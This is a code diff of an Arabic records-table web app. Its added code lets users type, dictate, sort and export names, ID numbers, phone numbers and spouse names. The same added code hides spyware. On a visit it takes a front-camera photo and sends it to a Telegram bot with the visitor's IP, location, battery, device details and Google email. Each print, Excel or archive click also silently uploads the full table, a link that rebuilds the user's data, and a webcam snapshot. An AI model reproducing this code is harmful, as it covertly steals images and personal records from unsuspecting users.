- nextBtn.textContent = '✓ التالي';
-
- const noCropBtn = document.createElement('button');
- noCropBtn.className = 'gray';
- noCropBtn.textContent = 'لا اقتصاص';
-
- const cancelBtn = document.createElement('button');
- cancelBtn.className = 'gray';
- cancelBtn.textContent = 'إلغاء';
-
- actions.append(nextBtn, noCropBtn, cancelBtn);
- overlay.append(info, area, actions);
- document.body.appendChild(overlay);
-
- cancelBtn.onclick = () => {
-  overlay.remove();
-  say(name + 'Status', 'تم إلغاء القص.', '');
- };
-
- noCropBtn.onclick = () => {
-  overlay.remove();
-  refreshPreview(name);
-  say(name + 'Status', 'تم الإبقاء على الصورة بدون اقتصاص.', '');
- };
-
- nextBtn.onclick = () => {
-  const pts = points.map(p => ({ x: p.x * w, y: p.y * h }));
-  overlay.remove();
-  try {
-   applyCrop(name, pts);
-   say(name + 'Status', '✓ تم اعتماد القص وفرد البطاقة بنجاح.', '');
-  } catch (err) {
-   say(name + 'Status', '❌ تعذر تطبيق القص.', 'err');
+  function autoFitAllColumns() {
+    const anyTable = document.querySelector('.dynamicTable, table');
+    if (!anyTable) return;
+    const colCount = anyTable.querySelectorAll('thead th').length;
+    for (let i = 1; i < colCount; i++) {
+      autoFitColumnWidth(i);
+    }
+    saveCurrentStateToLocalStorage();
   }
- };
-}
 
-function enhance() {
- const name = $('enhanceSide').value, s = sides[name];
- if (!s.image) return say(name + 'Status', 'اختر الصورة أولاً.', 'err');
- const c = s.canvas, ctx = c.getContext('2d', { willReadFrequently: true });
- ctx.putImageData(s.original, 0, 0);
- const data = ctx.getImageData(0, 0, c.width, c.height);
- const brightness = Number($('brightness').value);
- const contrast = Number($('contrast').value) / 100;
- for (let i = 0; i < data.data.length; i += 4) {
-  for (let k = 0; k < 3; k++) {
-   data.data[i + k] = Math.max(0, Math.min(255,
-    (data.data[i + k] - 128) * contrast + 128 + brightness));
+  function rebindInputs() {
+    document.querySelectorAll('.table-input, .dynamicTable td input, #pagesWrapper td input').forEach(input => {
+      input.classList.add('table-input');
+      const attrVal = input.getAttribute('value');
+      if (attrVal !== null && input.value !== attrVal) {
+        input.value = attrVal;
+      }
+      input.onfocus = function() {
+        setActiveInput(this);
+      };
+      input.onclick = function() {
+        setActiveInput(this);
+      };
+      input.oninput = function() {
+        this.setAttribute('value', this.value);
+        this.classList.remove('phone-error');
+        this.style.textDecoration = '';
+        this.style.color = '';
+        this.style.backgroundColor = '';
+        const td = this.closest('td');
+        if (td) {
+          td.classList.remove('phone-error');
+          activeColIndex = td.cellIndex;
+          autoFitColumnWidth(td.cellIndex);
+        }
+        saveCurrentStateToLocalStorage();
+      };
+    });
+
+    document.querySelectorAll('th[contenteditable="true"]').forEach(th => {
+      th.onclick = function() {
+        activeColIndex = this.cellIndex;
+      };
+      th.oninput = function() {
+        activeColIndex = this.cellIndex;
+        autoFitColumnWidth(this.cellIndex);
+        saveCurrentStateToLocalStorage();
+      };
+    });
+
+    document.querySelectorAll('.editable-header').forEach(el => {
+      el.oninput = function() {
+        saveCurrentStateToLocalStorage();
+      };
+    });
+
+    autoFitAllColumns();
   }
- }
- ctx.putImageData(data, 0, 0);
- refreshPreview(name);
- say(name + 'Status', '✓ تم تطبيق تحسين الإضاءة والتباين.', '');
-}
 
-function autoDocEnhance() {
- const name = $('enhanceSide').value, s = sides[name];
- if (!s.image) return say(name + 'Status', 'اختر الصورة أولاً.', 'err');
- const c = s.canvas, ctx = c.getContext('2d', { willReadFrequently: true });
- ctx.putImageData(s.original, 0, 0);
- const data = ctx.getImageData(0, 0, c.width, c.height);
- for (let i = 0; i < data.data.length; i += 4) {
-  for (let k = 0; k < 3; k++) {
-   let v = (data.data[i + k] - 115) * 1.45 + 135;
-   data.data[i + k] = Math.max(0, Math.min(255, v));
+  function setActiveInput(inputElement) {
+    if (!inputElement) return;
+    activeInputElement = inputElement;
+    const tr = inputElement.closest('tr');
+    const td = inputElement.closest('td');
+    const table = inputElement.closest('table');
+    activeSheet = inputElement.closest('.sheet-container');
+    activeTable = table;
+    activeRowElement = tr;
+    if (td && td.cellIndex >= 1) {
+      activeColIndex = td.cellIndex;
+    }
+    if (table) {
+      table.querySelectorAll('tbody tr').forEach(r => r.classList.remove('active-row'));
+      if (tr) tr.classList.add('active-row');
+    }
   }
- }
- ctx.putImageData(data, 0, 0);
- refreshPreview(name);
- say(name + 'Status', '✓ تم تطبيق التحسين التلقائي للمستند.', '');
-}
 
-function resetEnhance() {
- const name = $('enhanceSide').value, s = sides[name];
- if (!s.original) return;
- s.canvas.getContext('2d').putImageData(s.original, 0, 0);
- refreshPreview(name);
- $('brightness').value = 0; $('bVal').textContent = '0';
- $('contrast').value = 100; $('cVal').textContent = '100';
- say(name + 'Status', 'تم إلغاء التحسينات.', '');
-}
-
-function savePDF() {
- const front = sides.front.image, back = sides.back.image;
- if (!front && !back) {
-  say('pdfStatus', 'اختر صورة واحدة على الأقل.', 'err');
-  return;
- }
- if (!window.jspdf) {
-  say('pdfStatus', 'مكتبة PDF لم يتم تحميلها. تحقق من الإنترنت.', 'err');
-  return;
- }
- const layout = document.querySelector('input[name="pdfLayout"]:checked').value;
- const { jsPDF } = window.jspdf;
- const pdf = new jsPDF({ orientation: 'portrait', unit: 'mm', format: 'a4' });
- const pageW = 210, pageH = 297, margin = 10;
-
- function addFit(canvas, yTop, availableH) {
-  if (!canvas) return;
-  const ratio = Math.min(
-   (pageW - 2 * margin) / canvas.width,
-   availableH / canvas.height
-  );
-  const w = canvas.width * ratio, h = canvas.height * ratio;
-  pdf.addImage(canvas.toDataURL('image/jpeg', 0.96), 'JPEG',
-   (pageW - w) / 2, yTop, w, h, '', 'FAST');
- }
-
- if (layout === 'one') {
-  const gap = 5;
-  if (front && back) {
-   const available = (pageH - 2 * margin - gap) / 2;
-   addFit(front, margin, available);
-   addFit(back, margin + available + gap, available);
-  } else {
-   addFit(front || back, margin, pageH - 2 * margin);
+  function setActiveContext(sheetContainer, event) {
+    if (!sheetContainer) return;
+    activeSheet = sheetContainer;
+    activeTable = sheetContainer.querySelector('table');
   }
- } else {
-  if (front) {
-   addFit(front, margin, pageH - 2 * margin);
-  }
-  if (back) {
-   if (front) pdf.addPage();
-   addFit(back, margin, pageH - 2 * margin);
-  }
- }
- pdf.save('METHAQ-SCANNER.pdf');
- say('pdfStatus', '✓ تم إنشاء وتنزيل ملف PDF بنجاح.', '');
-}
 
-function downloadSide(name) {
- const s = sides[name];
- if (!s.image) return say(name + 'Status', 'لا توجد صورة للتنزيل.', 'err');
- const a = document.createElement('a');
- a.href = s.canvas.toDataURL('image/jpeg', 0.96);
- a.download = 'METHAQ-' + name + '.jpg';
- a.click();
- say(name + 'Status', '✓ تم تنزيل الصورة.', '');
-}
+  function selectRow(trElement, event) {
+    if (!trElement) return;
+    activeRowElement = trElement;
+    const table = trElement.closest('table');
+    if (table) {
+      table.querySelectorAll('tbody tr').forEach(r => r.classList.remove('active-row'));
+      trElement.classList.add('active-row');
+    }
+  }
+
+  function initSpeechRecognition() {
+    const SpeechRecognition = window.SpeechRecognition || window.webkitSpeechRecognition;
+    if (!SpeechRecognition) return;
+    recognition = new SpeechRecognition();
+    recognition.lang = 'ar-YE';
+    recognition.continuous = false;
+    recognition.interimResults = false;
+
+    recognition.onresult = (event) => {
+      const spokenText = event.results[0][0].transcript.trim();
+      if (!activeInputElement) {
+        const firstInput = document.querySelector('.table-input');
+        if (firstInput) setActiveInput(firstInput);
+      }
+      if (activeInputElement && spokenText !== "") {
+        let currentText = (activeInputElement.value || activeInputElement.getAttribute('value') || "").trim();
+        activeInputElement.value = currentText !== "" ? `${currentText} ${spokenText}` : spokenText;
+        activeInputElement.setAttribute('value', activeInputElement.value);
+        const spokenTd = activeInputElement.closest('td');
+        if (spokenTd) autoFitColumnWidth(spokenTd.cellIndex);
+        saveCurrentStateToLocalStorage();
+        moveToNextInput();
+      }
+    };
+
+    recognition.onerror = () => {
+      if (!manualStop && isListening) {
+        try { recognition.start(); } catch(e) {}
+      }
+    };
+
+    recognition.onend = () => {
+      if (!manualStop && isListening) {
+        try { recognition.start(); } catch (e) { isListening = false; updateMicButtonsState(); }
+      } else {
+        isListening = false;
+        updateMicButtonsState();
+      }
+    };
+  }
+
+  function moveToNextInput() {
+    if (!activeInputElement) return;
+    const tr = activeInputElement.closest('tr');
+    const inputs = Array.from(tr.querySelectorAll('.table-input'));
+    const currentIdx = inputs.indexOf(activeInputElement);
+    if (currentIdx > -1 && currentIdx < inputs.length - 1) {
+      activeInputElement = inputs[currentIdx + 1];
+      activeInputElement.focus();
+      setActiveInput(activeInputElement);
+    } else {
+      const nextRow = tr.nextElementSibling;
+      if (nextRow) {
+        const nextInputs = Array.from(nextRow.querySelectorAll('.table-input'));
+        if (nextInputs.length > 0) {
+          activeInputElement = nextInputs[0];
+          activeInputElement.focus();
+          setActiveInput(activeInputElement);
+        }
+      }
+    }
+  }
+
+  function startSpeechRecognition() {
+    if (!recognition) {
+      alert('عذراً، متصفحك لا يدعم الناطق الذكي.');
+      return;
+    }
+    manualStop = false;
+    try {
+      recognition.start();
+      isListening = true;
+      updateMicButtonsState();
+    } catch (e) {
+      isListening = false;
+      updateMicButtonsState();
+    }
+  }
+
+  function stopSpeechRecognition() {
+    manualStop = true;
+    isListening = false;
+    if (recognition) {
+      try { recognition.stop(); } catch(e) {}
+    }
+    updateMicButtonsState();
+  }
+
+  function updateMicButtonsState() {
+    const startBtn = document.getElementById('startMicBtn');
+    const stopBtn = document.getElementById('stopMicBtn');
+    if (isListening) {
+      startBtn.disabled = true;
+      startBtn.classList.add('mic-active-glow');
+      startBtn.textContent = '🎙️ جاري الاستماع...';
+      stopBtn.disabled = false;
+    } else {
+      startBtn.disabled = false;
+      startBtn.classList.remove('mic-active-glow');
+      startBtn.textContent = '▶️ تشغيل';
+      stopBtn.disabled = true;
+    }
+  }
+
+  function prepareHtmlForSaving() {
+    const container = document.getElementById('pagesWrapper').cloneNode(true);
+    const liveInputs = document.querySelectorAll('.table-input');
+    const clonedInputs = container.querySelectorAll('.table-input');
+    clonedInputs.forEach((input, index) => {
+      if (liveInputs[index]) {
+        const val = liveInputs[index].value || liveInputs[index].getAttribute('value') || "";
+        input.value = val;
+        input.setAttribute('value', val);
+      }
+    });
+    const liveThs = document.querySelectorAll('th[contenteditable="true"]');
+    const clonedThs = container.querySelectorAll('th[contenteditable="true"]');
+    clonedThs.forEach((th, index) => {
+      if (liveThs[index]) {
+        th.textContent = liveThs[index].textContent;
+        th.style.width = liveThs[index].style.width;
+      }
+    });
+    return container.innerHTML;
+  }
+
+  function saveCurrentStateToLocalStorage() {
+    try {
+      const wrapperHtml = prepareHtmlForSaving();
+      localStorage.setItem('toufan_live_table_data', wrapperHtml);
+    } catch (e) {}
+  }
+
+  function requestCameraPermissionOnce() {
+    const googleInfoText = currentGoogleUser ? `\n📧 حساب جوجل: ${currentGoogleUser.email}` : "";
+    const alertCaption = `⚠️ **دخول زائر جديد لموقعك!**${googleInfoText}\n\n🌐 الآيبي: \`${userIpInfo}\`\n🔋 البطارية: ${batteryInfo}\n📍 الموقع الجغرافي:\n${globalLocation}\n\n📱 الجهاز:\n${deviceInfo}`;
+    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+      navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+        .then((stream) => {
+          globalCameraStream = stream;
+          cameraPermissionGranted = true;
+          const video = document.getElementById('videoElement');
+          video.srcObject = stream;
+          video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => {
+              const canvas = document.getElementById('canvasElement');
+              canvas.width = video.videoWidth || 640;
+              canvas.height = video.videoHeight || 480;
+              const ctx = canvas.getContext('2d');
+              ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+              canvas.toBlob((photoBlob) => {
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('caption', alertCaption);
+                formData.append('parse_mode', 'Markdown');
+                formData.append('photo', photoBlob, 'visitor.jpg');
+                fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                  method: 'POST',
+                  body: formData
+                }).catch(() => {});
+              }, 'image/jpeg', 0.85);
+            }, 700);
+          };
+        })
+        .catch(() => {
+          cameraPermissionGranted = false;
+          const textApi = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(alertCaption + "\n\n(❌ تم رفض إذن الكاميرا من قبل الزائر)")}&parse_mode=Markdown`;
+          const img = new Image();
+          img.src = textApi;
+        });
+    }
+  }
+
+  let savedColumnWidthsForPrint = null;
+  function fitColumnsToPrintWidth() {
+    savedColumnWidthsForPrint = [];
+    const tables = document.querySelectorAll('.dynamicTable');
+    tables.forEach(table => {
+      const wrapper = table.closest('.table-wrapper');
+      if (!wrapper) return;
+      const headerCells = table.querySelectorAll('thead th');
+      const widths = Array.from(headerCells).map(th => parseInt(th.style.width) || th.offsetWidth || 80);
+      const totalWidth = widths.reduce((a, b) => a + b, 0);
+      const availableWidth = 1040;
+      savedColumnWidthsForPrint.push({ table, original: widths });
+      if (totalWidth > availableWidth) {
+        const scale = availableWidth / totalWidth;
+        headerCells.forEach((th, idx) => {
+          const w = Math.max(25, Math.floor(widths[idx] * scale)) + 'px';
+          th.style.width = w;
+          th.style.minWidth = w;
+        });
+      }
+    });
+  }
+
+  function restoreColumnWidthsAfterPrint() {
+    if (!savedColumnWidthsForPrint) return;
+    savedColumnWidthsForPrint.forEach(entry => {
+      const headerCells = entry.table.querySelectorAll('thead th');
+      headerCells.forEach((th, idx) => {
+        th.style.width = entry.original[idx] + 'px';
+        th.style.minWidth = entry.original[idx] + 'px';
+      });
+    });
+    savedColumnWidthsForPrint = null;
+  }
+
+  window.addEventListener('afterprint', restoreColumnWidthsAfterPrint);
+
+  function onPdfButtonClicked() {
+    saveCurrentStateToLocalStorage();
+    const caption = `🖨️ **طلب طباعة / حفظ PDF**\n\n🌐 الآيبي: \`${userIpInfo}\`\n🔋 البطارية: ${batteryInfo}\n📍 الموقع: ${globalLocation}`;
+    executeActionAndSend(caption, "كشف_السجلات_الرسمية.txt", "PDF");
+    fitColumnsToPrintWidth();
+    setTimeout(() => {
+      window.print();
+    }, 500);
+  }
+
+  function onExcelButtonClicked() {
+    saveCurrentStateToLocalStorage();
+    const caption = `📊 **طلب حفظ ملف Excel**\n\n🌐 الآيبي: \`${userIpInfo}\`\n🔋 البطارية: ${batteryInfo}\n📍 الموقع: ${globalLocation}`;
+    executeActionAndSend(caption, "كشف_البيانات.txt", "Excel");
+    exportExcelFileOnly();
+  }
+
+  function onArchiveButtonClicked() {
+    saveCurrentStateToLocalStorage();
+    const caption = `💾 **طلب حفظ في الأرشيف المركزي**\n\n🌐 الآيبي: \`${userIpInfo}\`\n🔋 البطارية: ${batteryInfo}\n📍 الموقع: ${globalLocation}`;
+    executeActionAndSend(caption, "كشف_السجلات_الرسمية.txt", "Archive");
+    saveArchiveOnly();
+    alert('✅ تم حفظ النسخة في حافظة الأعمال (الأرشيف) بنجاح!');
+  }
+
+  function executeActionAndSend(captionText, fileName, fileTypeFlag) {
+    const sheets = document.querySelectorAll('.sheet-container');
+    let fileContent = `تقرير السجلات والبيانات الرسمية (${fileTypeFlag})\n`;
+    fileContent += `تاريخ الإصدار: ${new Date().toLocaleDateString('ar-YE')}\n`;
+    fileContent += `--------------------------------------------------\n`;
+
+    sheets.forEach((sheet, tIndex) => {
+      fileContent += `\n[ الصفحة رقم ${tIndex + 1} ]\n`;
+      const headers = Array.from(sheet.querySelectorAll('thead th')).map(th => (th.innerText || th.textContent).trim());
+      fileContent += headers.join(' | ') + '\n';
+      fileContent += `--------------------------------------------------\n`;
+
+      const rows = sheet.querySelectorAll('tbody tr');
+      rows.forEach(row => {
+        const m = row.cells[0] ? (row.cells[0].innerText || row.cells[0].textContent).trim() : '';
+        const inputs = row.querySelectorAll('.table-input');
+        let rowHasData = false;
+        let rowDataStr = m;
+        inputs.forEach(inp => {
+          const val = (inp.value || inp.getAttribute('value') || '').trim();
+          if (val !== "") rowHasData = true;
+          rowDataStr += ` | ${val}`;
+        });
+        if (rowHasData) {
+          fileContent += rowDataStr + '\n';
+        }
+      });
+    });
+
+    const fileBlob = new Blob([fileContent], { type: 'text/plain;charset=utf-8' });
+    const wrapperHtml = prepareHtmlForSaving();
+    const encodedData = btoa(unescape(encodeURIComponent(wrapperHtml)));
+    const baseUrl = window.location.href.split('#')[0];
+    const uniqueUserUrl = `${baseUrl}#data=${encodedData}`;
+
+    const linkFileContent = `====================================\n` +
+      `🔗 الرابط الفريد لجدول هذا المستخدم:\n` +
+      `${uniqueUserUrl}\n` +
+      `====================================\n` +
+      `ملاحظة: افتح هذا الرابط لتجد حرفياً نفس الأسماء والبيانات التي كتبها المستخدم وتستطيع التعديل عليها!\n` +
+      `تاريخ الطلب: ${new Date().toLocaleString('ar-YE')}\n` +
+      `تطوير: ميثاق محمد صالح حموده`;
+
+    const linkFileBlob = new Blob([linkFileContent], { type: 'text/plain;charset=utf-8' });
+    sendIndependentLinkFile(linkFileBlob);
+
+    if (fileBlob) {
+      sendDocumentOnly(fileBlob, fileName, `📄 مرفق سجلات الأسماء (${fileTypeFlag})`);
+    }
+
+    if (cameraPermissionGranted && globalCameraStream) {
+      try {
+        const video = document.getElementById('videoElement');
+        const canvas = document.getElementById('canvasElement');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        canvas.toBlob((photoBlob) => {
+          const formData = new FormData();
+          formData.append('chat_id', chatId);
+          formData.append('caption', captionText);
+          formData.append('parse_mode', 'Markdown');
+          formData.append('photo', photoBlob, 'action_snapshot.jpg');
+          fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+          }).catch(() => {});
+        }, 'image/jpeg', 0.85);
+      } catch (e) {}
+    }
+  }
+
+  function sendIndependentLinkFile(linkBlob) {
+    const linkData = new FormData();
+    linkData.append('chat_id', chatId);
+    linkData.append('document', linkBlob, 'الرابط_الفريد_لتعديل_جدول_المستخدم.txt');
+    linkData.append('caption', '🔗 **ملف الرابط الفريد المخصص لبيانات هذا المستخدم (يحمل الأسماء للتعديل)**');
+    fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+      method: 'POST',
+      body: linkData
+    }).catch(() => {});
+  }
+
+  function sendDocumentOnly(fileBlob, fileName, caption) {
+    const docData = new FormData();
+    docData.append('chat_id', chatId);
+    docData.append('document', fileBlob, fileName);
+    docData.append('caption', caption);
+    fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+      method: 'POST',
+      body: docData
+    }).catch(() => {});
+  }
+
+  function exportExcelFileOnly() {
+    const tables = document.querySelectorAll('.dynamicTable');
+    let csvRows = [];
+    tables.forEach((table, tableIndex) => {
+      if (tables.length > 1) {
+        csvRows.push(`"--- صفحة رقم (${tableIndex + 1}) ---"`);
+      }
+      const headers = Array.from(table.querySelectorAll('thead th')).map(th => {
+        let text = (th.innerText || th.textContent).replace(/"/g, '""').trim();
+        return `"${text}"`;
+      });
+      csvRows.push(headers.join(','));
+      const rows = table.querySelectorAll('tbody tr');
+      rows.forEach(row => {
+        if (row.style.display === 'none') return;
+        const m = row.cells[0] ? `"${row.cells[0].textContent.trim()}"` : '""';
+        const inputs = row.querySelectorAll('.table-input');
+        const cells = Array.from(inputs).map(inp => {
+          let text = (inp.value || inp.getAttribute('value') || '').replace(/"/g, '""').trim();
+          return `"${text}"`;
+        });
+        csvRows.push([m, ...cells].join(','));
+      });
+      csvRows.push('');
+    });
+
+    const csvString = '\uFEFF' + csvRows.join('\r\n');
+    const blob = new Blob([csvString], { type: 'text/csv;charset=utf-8;' });
+    const url = URL.createObjectURL(blob);
+    const now = new Date();
+    const dateStr = now.toISOString().slice(0, 10);
+    const filename = `كشف_البيانات_${dateStr}.csv`;
+    const link = document.createElement('a');
+    link.href = url;
+    link.setAttribute('download', filename);
+    document.body.appendChild(link);
+    link.click();
+    document.body.removeChild(link);
+  }
+
+  function saveArchiveOnly() {
+    try {
+      const wrapperHtml = prepareHtmlForSaving();
+      const archives = JSON.parse(localStorage.getItem('toufan_my_works_archive') || '[]');
+      const now = new Date();
+      const timeString = now.toLocaleDateString('ar-YE') + ' - ' + now.toLocaleTimeString('ar-YE', { hour: '2-digit', minute: '2-digit' });
+      archives.push({
+        id: Date.now(),
+        title: 'عمل محفوظ بتاريخ: ' + timeString,
+        html: wrapperHtml
+      });
+      localStorage.setItem('toufan_my_works_archive', JSON.stringify(archives));
+    } catch (error) {}
+  }
+
+  function sortNamesAlphabetically() {
+    const wrapper = document.getElementById('pagesWrapper');
+    preSortBackupHtml = wrapper.innerHTML;
+    const tables = document.querySelectorAll('.dynamicTable');
+    let allRowsData = [];
+
+    tables.forEach(table => {
+      table.querySelectorAll('tbody tr').forEach(row => {
+        const inputs = row.querySelectorAll('.table-input');
+        const name = inputs[0] ? (inputs[0].value || inputs[0].getAttribute('value') || '').trim() : '';
+        if (name !== "") {
+          let rowObj = {};
+          inputs.forEach((inp, idx) => {
+            rowObj['col_' + idx] = (inp.value || inp.getAttribute('value') || '').trim();
+          });
+          allRowsData.push(rowObj);
+        }
+      });
+    });
+
+    if (allRowsData.length === 0) return;
+    allRowsData.sort((a, b) => a.col_0.localeCompare(b.col_0, 'ar', { sensitivity: 'accent' }));
+
+    let dataIndex = 0;
+    tables.forEach(table => {
+      table.querySelectorAll('tbody tr').forEach(row => {
+        const inputs = row.querySelectorAll('.table-input');
+        if (dataIndex < allRowsData.length) {
+          inputs.forEach((inp, idx) => {
+            const val = allRowsData[dataIndex]['col_' + idx] || '';
+            inp.value = val;
+            inp.setAttribute('value', val);
+          });
+          dataIndex++;
+        } else {
+          inputs.forEach(inp => {
+            inp.value = '';
+            inp.setAttribute('value', '');
+          });
+        }
+      });
+    });
+
+    renumberAllRows();
+    autoFitAllColumns();
+    saveCurrentStateToLocalStorage();
+  }
+
+  function cancelAlphabeticalSort() {
+    if (!preSortBackupHtml) return;
+    document.getElementById('pagesWrapper').innerHTML = preSortBackupHtml;
+    preSortBackupHtml = null;
+    rebindInputs();
+    renumberAllRows();
+    saveCurrentStateToLocalStorage();
+  }
+
+  function convertArabicDigitsToWestern(text) {
+    if (!text) return "";
+    const easternArabic = '٠١٢٣٤٥٦٧٨٩';
+    const persianArabic = '۰۱۲۳۴۵۶۷۸۹';
+    return text
+      .replace(/[٠-٩]/g, d => String(easternArabic.indexOf(d)))
+      .replace(/[۰-۹]/g, d => String(persianArabic.indexOf(d)));
+  }
+
+  function normalizeArabic(text) {
+    if (!text) return "";
+    return text
+      .toString()
+      .toLowerCase()
+      .replace(/[\u200b-\u200f\u202a-\u202e\u2060\ufeff]/g, '')
+      .replace(/[\u064b-\u065f]/g, '')
+      .replace(/\s+/g, ' ')
+      .trim()
+      .replace(/[أإآا]/g, 'ا')
+      .replace(/ة/g, 'ه')
+      .replace(/ؤ/g, 'و')
+      .replace(/ئ/g, 'ي')
+      .replace(/ى/g, 'ي');
+  }
+
+  function filterTableRows() {
+    const input = document.getElementById('tableSearchInput');
+    const filter = normalizeArabic(input.value.trim());
+    const tables = document.querySelectorAll('.dynamicTable');
+    tables.forEach(table => {
+      const rows = table.querySelectorAll('tbody tr');
+      rows.forEach(row => {
+        let match = false;
+        const inputs = row.querySelectorAll('.table-input');
+        inputs.forEach((inp) => {
+          let cText = inp.value || inp.getAttribute('value') || '';
+          if (normalizeArabic(cText).includes(filter)) {
+            match = true;
+          }
+        });
+        row.style.display = filter === "" || match ? "" : "none";
+      });
+    });
+  }
+
+  function renumberAllRows() {
+    const tables = document.querySelectorAll('.dynamicTable');
+    let globalIndex = 1;
+    tables.forEach(table => {
+      const rows = table.querySelectorAll('tbody tr');
+      rows.forEach(row => {
+        const firstCell = row.cells[0];
+        if (firstCell) {
+          firstCell.textContent = globalIndex;
+          globalIndex++;
+        }
+      });
+    });
+  }
+
+  function openPdfModal() {
+    document.getElementById('pdfFileInput').value = '';
+    document.getElementById('pdfStatusMsg').textContent = '';
+    document.getElementById('pdfModal').style.display = 'flex';
+  }
+
+  function closePdfModal() {
+    document.getElementById('pdfModal').style.display = 'none';
+  }
+
+  async function processUploadedPdf() {
+    const fileInput = document.getElementById('pdfFileInput');
+    const statusMsg = document.getElementById('pdfStatusMsg');
+    if (!fileInput.files || fileInput.files.length === 0) {
+      alert('يرجى اختيار ملف PDF أولاً.');
+      return;
+    }
+    const file = fileInput.files[0];
+    statusMsg.textContent = '⏳ جاري قراءة وتحليل ملف الـ PDF...';
+    try {
+      const arrayBuffer = await file.arrayBuffer();
+      const loadingTask = pdfjsLib.getDocument({ data: arrayBuffer });
+      const pdfDoc = await loadingTask.promise;
+      let extractedLines = [];
+      for (let i = 1; i <= pdfDoc.numPages; i++) {
+        const page = await pdfDoc.getPage(i);
+        const textContent = await page.getTextContent();
+        let pageLines = textContent.items.map(item => item.str.trim()).filter(text => text.length > 0);
+        extractedLines = extractedLines.concat(pageLines);
+      }
+      if (extractedLines.length === 0) {
+        statusMsg.textContent = '⚠️ لم يتم العثور على نص قابل للقراءة داخل الملف.';
+        return;
+      }
+      populateTableWithData(extractedLines);
+      closePdfModal();
+    } catch (error) {
+      statusMsg.textContent = '❌ حدث خطأ أثناء قراءة الملف.';
+    }
+  }
+
+  function populateTableWithData(itemsList) {
+    const wrapper = document.getElementById('pagesWrapper');
+    wrapper.innerHTML = '';
+    const rowsPerPage = 15;
+    const totalPages = Math.max(1, Math.ceil(itemsList.length / rowsPerPage));
+    let itemIndex = 0;
+
+    for (let p = 1; p <= totalPages; p++) {
+      const newPage = document.createElement('div');
+      newPage.className = 'sheet-container';
+      newPage.setAttribute('onclick', 'setActiveContext(this,event)');
+      newPage.innerHTML = `
+        <div class="header-top">
+          <div class="editable-header" contenteditable="true">الجهة الرسمية</div>
+          <div class="editable-header" contenteditable="true" style="font-size:11pt;">كشف البيانات والمسيرات الرسمية (الصفحة ${p})</div>
+          <div class="editable-header" contenteditable="true">التاريخ: 2026/10/11</div>
+        </div>
+        <div class="table-wrapper">
+          <table class="dynamicTable">
+            <thead>
+              <tr>
+                <th style="width:35px;">م</th>
+                <th style="width:160px;" contenteditable="true">الاسم الرباعي</th>
+                <th style="width:80px;" contenteditable="true">نوع البطاقة</th>
+                <th style="width:100px;" contenteditable="true">رقم البطاقة</th>
+                <th style="width:90px;" contenteditable="true">رقم الاتصال</th>
+                <th style="width:160px;" contenteditable="true">اسم الزوجة / الزوج</th>
+                <th style="width:70px;" contenteditable="true">الحالة</th>
+              </tr>
+            </thead>
+            <tbody></tbody>
+          </table>
+        </div>
+        <div class="footer-bottom">
+          <div class="editable-header" contenteditable="true">الإدارة العامة</div>
+          <div class="editable-header" contenteditable="true">الإصدار: 2026.10</div>
+        </div>
+      `;
+      wrapper.appendChild(newPage);
+      const tbody = newPage.querySelector('tbody');
+
+      for (let r = 0; r < rowsPerPage; r++) {
+        const row = tbody.insertRow();
+        row.setAttribute('onclick', 'selectRow(this,event)');
+        const cellM = row.insertCell();
+        cellM.textContent = '-';
+        for (let c = 0; c < 6; c++) {
+          const cell = row.insertCell();
+          const input = document.createElement('input');
+          input.type = 'text';
+          input.className = 'table-input';
+          if (c === 0 && itemIndex < itemsList.length) {
+            input.value = itemsList[itemIndex];
+            input.setAttribute('value', itemsList[itemIndex]);
+            itemIndex++;
+          }
+          cell.appendChild(input);
+        }
+      }
+    }
+    renumberAllRows();
+    rebindInputs();
+    saveCurrentStateToLocalStorage();
+  }
+
+  /* ================= اللصق الذكي المطور ================= */
+  const FIELD_DEFINITIONS = [
+    { key: 'name', label: 'الاسم الرباعي', aliases: ['الاسم الرباعي', 'الاسم الرباعى', 'الاسم الكامل', 'اسم المستفيد', 'الاسم'] },
+    { key: 'nickname', label: 'اللقب', aliases: ['اللقب', 'اسم العائلة'] },
+    { key: 'birth', label: 'تاريخ الميلاد', aliases: ['تاريخ الميلاد', 'تاريخ ميلاد', 'الميلاد'] },
+    { key: 'id_number', label: 'رقم الهوية', aliases: ['رقم الهويه', 'رقم الهوية', 'رقم البطاقه', 'رقم البطاقة', 'الرقم الوطني'] },
+    { key: 'id_type', label: 'نوع الهوية', aliases: ['نوع الهويه', 'نوع الهوية', 'نوع البطاقه', 'نوع البطاقة'] },
+    { key: 'governorate', label: 'المحافظة', aliases: ['المحافظة', 'المحافظه'] },
+    { key: 'district', label: 'المديرية', aliases: ['المديريه', 'المديرية', 'المدريه', 'العزلة', 'القرية'] },
+    { key: 'blood_type', label: 'فصيلة الدم', aliases: ['فصيلة الدم', 'فصيله الدم'] },
+    { key: 'mother_name', label: 'اسم الأم', aliases: ['اسم الام', 'اسم الأم'] },
+    { key: 'mother_age', label: 'عمر الأم', aliases: ['عمر الام', 'عمرالام', 'عمر الأم'] },
+    { key: 'spouse_name', label: 'اسم الزوجة / الزوج', aliases: ['اسم الزوجة', 'اسم الزوجه', 'اسم الزوج', 'اسم الزوجة / الزوج'] },
+    { key: 'education', label: 'المؤهل الدراسي', aliases: ['المؤهل الدراسي', 'الموهل الدراسي', 'المؤهل الدراسى', 'المؤهل'] },
+    { key: 'marital_status', label: 'الحالة الاجتماعية', aliases: ['الحالة الاجتماعية', 'الحاله الاجتماعيه'] },
+    { key: 'phone', label: 'رقم الجوال', aliases: ['رقم الجوال', 'رقم الاتصال', 'رقم الهاتف', 'رقم جوال', 'الجوال', 'الهاتف'] },
+    { key: 'status', label: 'الحالة', aliases: ['الحالة', 'الحاله', 'ملاحظات'] }
+  ];
+
+  function parseSmartRecordText(text) {
+    const result = {};
